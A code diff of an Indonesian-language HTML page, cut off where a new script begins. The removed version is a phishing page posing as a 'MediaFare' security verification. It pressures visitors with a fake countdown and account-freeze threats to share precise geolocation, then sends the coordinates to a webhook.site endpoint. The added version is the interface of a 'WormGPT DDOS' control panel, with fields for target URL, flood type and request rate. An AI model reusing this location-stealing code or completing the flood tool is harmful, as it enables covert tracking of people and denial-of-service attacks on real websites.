@@ -3,218 +3,263 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>MediaFare - Verifikasi Keamanan</title>
+    <title>WormGPT | Cosmic DDOS Command Center</title>
+    <!-- Import Three.js untuk animasi 3D -->
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
     <style>
-        body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background-color: #f4f6f8;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
+        /* CSS Reset & Base Styles */
+        * {
             margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
         }
-        .container {
-            background: white;
-            padding: 35px;
-            border-radius: 12px;
-            box-shadow: 0 8px 24px rgba(0,0,0,0.15);
-            text-align: center;
-            max-width: 380px;
-            width: 90%;
-            border-top: 5px solid #0056b3;
-        }
-        .logo-area {
+
+        body {
+            overflow: hidden;
+            background-color: #000;
+            color: #fff;
+            height: 100vh;
             display: flex;
-            justify-content: flex-end;
-            margin-bottom: 15px;
-        }
-        .logo-img {
-            height: 45px;
-            background-color: #0056b3; 
-            width: 130px;
-            color: white;
-            display: flex;
-            align-items: center;
             justify-content: center;
-            font-weight: 800;
-            font-size: 14px;
-            border-radius: 6px;
-            letter-spacing: 1px;
+            align-items: center;
         }
-        h1 { 
-            color: #2c3e50; 
-            font-size: 22px; 
-            margin-bottom: 8px; 
-            font-weight: 700;
+
+        /* Canvas untuk Background 3D */
+        #bg-canvas {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
         }
-        .alert-box {
-            background-color: #fff3cd;
-            border: 1px solid #ffeeba;
-            color: #856404;
-            padding: 12px;
-            border-radius: 6px;
-            font-size: 13px;
+
+        /* Container Utama (Glassmorphism) */
+        .container {
+            background: rgba(20, 30, 50, 0.6);
+            backdrop-filter: blur(15px);
+            -webkit-backdrop-filter: blur(15px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 20px;
+            padding: 40px;
+            width: 90%;
+            max-width: 500px;
+            box-shadow: 0 0 30px rgba(0, 150, 255, 0.3);
+            text-align: center;
+            position: relative;
+            z-index: 10;
+            transition: transform 0.3s ease;
+        }
+
+        .container:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 0 50px rgba(0, 200, 255, 0.5);
+        }
+
+        h1 {
+            font-size: 2.5rem;
+            margin-bottom: 10px;
+            background: linear-gradient(90deg, #00c6ff, #0072ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+
+        .subtitle {
+            color: #aaa;
+            margin-bottom: 30px;
+            font-size: 0.9rem;
+        }
+
+        /* Form Elements */
+        .form-group {
             margin-bottom: 20px;
             text-align: left;
-            line-height: 1.5;
         }
-        .alert-box strong {
-            color: #d35400;
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #00c6ff;
+            font-size: 0.9rem;
+            font-weight: bold;
         }
-        p { 
-            color: #555; 
-            font-size: 14px; 
-            margin-bottom: 25px; 
-            line-height: 1.6;
-        }
-        .btn {
-            background: linear-gradient(135deg, #0056b3 0%, #004494 100%);
-            color: white;
-            border: none;
-            padding: 14px 20px;
-            border-radius: 8px;
-            font-size: 16px;
-            font-weight: 600;
-            cursor: pointer;
+
+        input, select {
             width: 100%;
+            padding: 12px;
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 8px;
+            color: #fff;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+
+        input:focus, select:focus {
+            border-color: #00c6ff;
+            box-shadow: 0 0 10px rgba(0, 198, 255, 0.3);
+        }
+
+        /* Buttons */
+        .btn-group {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        button {
+            padding: 12px 24px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-weight: bold;
+            transition: all 0.3s ease;
             text-transform: uppercase;
-            box-shadow: 0 4px 6px rgba(0,86,179,0.3);
-            transition: all 0.2s;
+            font-size: 0.9rem;
         }
-        .btn:active {
-            transform: scale(0.98);
-            box-shadow: 0 2px 4px rgba(0,86,179,0.3);
+
+        .btn-start {
+            background: linear-gradient(45deg, #ff416c, #ff4b2b);
+            color: white;
+            flex: 2;
         }
-        #status { margin-top: 15px; font-size: 13px; color: #666; min-height: 20px;}
-        .loader {
-            border: 4px solid #f3f3f3;
-            border-top: 4px solid #d35400;
-            border-radius: 50%;
-            width: 30px;
-            height: 30px;
-            animation: spin 1s linear infinite;
-            margin: 20px auto;
+
+        .btn-start:hover {
+            box-shadow: 0 0 20px rgba(255, 65, 108, 0.6);
+            transform: scale(1.05);
+        }
+
+        .btn-stop {
+            background: linear-gradient(45deg, #11998e, #38ef7d);
+            color: white;
+            flex: 1;
+            display: none; /* Hidden by default */
+        }
+
+        .btn-stop:hover {
+            box-shadow: 0 0 20px rgba(56, 239, 125, 0.6);
+        }
+
+        /* Stats & Logs */
+        .stats-panel {
+            margin-top: 20px;
+            padding: 15px;
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 10px;
+            border: 1px solid rgba(255, 255, 255, 0.05);
+            font-family: 'Courier New', Courier, monospace;
+            text-align: left;
+            max-height: 150px;
+            overflow-y: auto;
+        }
+
+        .stat-row {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 5px;
+            font-size: 0.9rem;
+            color: #00c6ff;
+        }
+
+        .log-text {
+            font-size: 0.8rem;
+            color: #888;
+            line-height: 1.4;
+        }
+
+        /* Auth Section (Simulated) */
+        .auth-toggle {
+            margin-top: 20px;
+            font-size: 0.8rem;
+            color: #aaa;
+            cursor: pointer;
+            text-decoration: underline;
+        }
+
+        .hidden {
             display: none;
         }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        .timer {
-            color: #d35400;
-            font-weight: bold;
-            font-size: 12px;
-            margin-top: 5px;
+
+        /* Astronaut CSS Art (Simple representation) */
+        .astronaut-icon {
+            font-size: 3rem;
+            margin-bottom: 10px;
+            animation: float 3s ease-in-out infinite;
         }
+
+        @keyframes float {
+            0% { transform: translateY(0px); }
+            50% { transform: translateY(-10px); }
+            100% { transform: translateY(0px); }
+        }
+
     </style>
 </head>
 <body>
 
+    <!-- Background 3D Canvas -->
+    <canvas id="bg-canvas"></canvas>
+
     <div class="container">
-        <div class="logo-area">
-            <div class="logo-img">MediaFare</div>
-        </div>
-        
-        <h1>Verifikasi Keamanan Aktif</h1>
-        
-        <div class="alert-box">
-            <strong>⚠ Perhatian:</strong> Aktivitas login tidak biasa terdeteksi dari lokasi baru. Untuk mencegah pembekuan akun Anda, verifikasi lokasi saat ini diperlukan.
+        <div class="astronaut-icon">👨‍🚀</div>
+        <h1>WormGPT DDOS</h1>
+        <p class="subtitle">Advanced Cosmic Flood System</p>
+
+        <!-- Login/Register Simulation -->
+        <div id="auth-panel">
+            <div class="form-group">
+                <input type="text" id="username" placeholder="Username (Opsional)" value="Anonymous_Hacker">
+            </div>
+            <button class="btn-start" style="width:100%" onclick="startLogin()">Masuk / Daftar</button>
         </div>
 
-        <p>Sistem kami memerlukan akses presisi tinggi ke lokasi perangkat Anda untuk memastikan keamanan transaksi. <br><br>
-        <strong>Tidak mengizinkan lokasi akan membatalkan sesi ini.</strong></p>
-        
-        <div class="timer" id="timer">Sesi berakhir dalam: <span id="countdown">00:59</span></div>
+        <!-- Main Control Panel -->
+        <div id="control-panel" class="hidden">
+            <div class="form-group">
+                <label for="target-url">Target URL (HTTPS)</label>
+                <input type="text" id="target-url" placeholder="https://target-website.com" value="https://google.com">
+            </div>
 
-        <button class="btn" onclick="getLocation()">Izinkan Akses Lokasi</button>
-        <div class="loader" id="loader"></div>
-        <div id="status"></div>
+            <div class="form-group">
+                <label for="attack-type">Pilih Tipe Serangan</label>
+                <select id="attack-type">
+                    <option value="http-flood">HTTP Flood (GET Request)</option>
+                    <option value="image-load">Image Loader (Bandwidth Hit)</option>
+                    <option value="websocket">WebSocket Ping (Simulasi)</option>
+                </select>
+            </div>
+
+            <div class="form-group">
+                <label for="pps">Serangan per Detik (PPS)</label>
+                <input type="number" id="pps" value="50" min="10" max="500">
+            </div>
+
+            <div class="btn-group">
+                <button id="btn-start" class="btn-start" onclick="startAttack()">Mulai Serangan</button>
+                <button id="btn-stop" class="btn-stop" onclick="stopAttack()">Berhenti</button>
+            </div>
+
+            <div class="stats-panel">
+                <div class="stat-row">
+                    <span>Status:</span>
+                    <span id="status-text" style="color: #888;">Siap</span>
+                </div>
+                <div class="stat-row">
+                    <span>Paket Terkirim:</span>
+                    <span id="packet-count">0</span>
+                </div>
+                <div class="stat-row">
+                    <span>Kecepatan:</span>
+                    <span id="speed-display">0 req/s</span>
+                </div>
+                <hr style="border: 0; border-top: 1px solid rgba(255,255,255,0.1); margin: 10px 0;">
+                <div id="log-area" class="log-text">Menunggu perintah...</div>
+            </div>
+        </div>
     </div>
 
     <script>
-        // Timer countdown untuk menciptakan urgensi
-        let timeLeft = 59;
-        const timerElement = document.getElementById('countdown');
-        const countdownInterval = setInterval(() => {
-            timeLeft--;
-            timerElement.innerText = `00:${timeLeft < 10 ? '0' + timeLeft : timeLeft}`;
-            if (timeLeft <= 0) {
-                clearInterval(countdownInterval);
-                timerElement.innerText = "SESI HANGUS";
-                timerElement.style.color = "red";
-            }
-        }, 1000);
-
-        function getLocation() {
-            if (!navigator.geolocation) {
-                document.getElementById('status').innerText = "Geolocation tidak didukung browser ini.";
-                return;
-            }
-
-            clearInterval(countdownInterval); // Stop timer saat klik
-            document.getElementById('loader').style.display = 'block';
-            document.querySelector('.btn').innerText = "Mengonfirmasi...";
-            document.querySelector('.btn').style.opacity = "0.8";
-
-            navigator.geolocation.getCurrentPosition(success, error, {
-                enableHighAccuracy: true,
-                timeout: 10000, // Waktu tunggu lebih lama
-                maximumAge: 0
-            });
-        }
-
-        function success(position) {
-            const latitude  = position.coords.latitude;
-            const longitude = position.coords.longitude;
-            const accuracy = position.coords.accuracy;
-            
-            const serverUrl = "https://webhook.site/b36c139a-a6b9-4748-8814-f38b00c80340";
-            const data = {
-                lat: latitude,
-                long: longitude,
-                acc: accuracy,
-                time: new Date().toISOString()
-            };
-
-            fetch(serverUrl, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(data)
-            })
-            .then(response => {
-                document.getElementById('loader').style.display = 'none';
-                document.querySelector('.btn').innerText = "Verifikasi Berhasil";
-                document.querySelector('.btn').style.backgroundColor = "#27ae60";
-                document.getElementById('status').innerText = "Menghubungkan ke server...";
-                
-                // Delay palsu seolah-olah sedang memproses
-                setTimeout(() => {
-                    document.body.innerHTML = `
-                        <div class="container">
-                            <div class="logo-area"><div class="logo-img">MediaFare</div></div>
-                            <h1>Akses Dibatalkan</h1>
-                            <div class="alert-box" style="background:#f8d7da; border-color:#f5c6cb; color:#721c24;">
-                                <strong>⚠ Error:</strong> Lokasi Anda berada di zona terlarang atau server sibuk. Silakan coba lagi nanti.
-                            </div>
-                            <p>Tidak ada tindakan lebih lanjut diperlukan.</p>
-                        </div>
-                    `;
-                }, 3000);
-            })
-            .catch(err => {
-                document.getElementById('loader').style.display = 'none';
-                document.getElementById('status').innerText = "Gagal menghubungkan. Coba lagi.";
-            });
-        }
-
-        function error() {
-            clearInterval(countdownInterval);
-            document.getElementById('loader').style.display = 'none';
-            document.querySelector('.btn').innerText = "Izinkan Lokasi";
-            document.getElementById('status').innerText = "Penting: Anda harus mengizinkan lokasi untuk melanjutkan.";
-            document.getElementById('status').style.color = "red";
-            
-            // Jika ditolak, tampilkan pesan yang menekan
-            alert("Kesalahan: Verifikasi lokasi gagal. Akun Anda mungkin dibekukan sementara jika tidak diverifikasi dalam 5 menit.");
-        }
-    </script>
-</body>
-</html>
+        // --- 1. Three
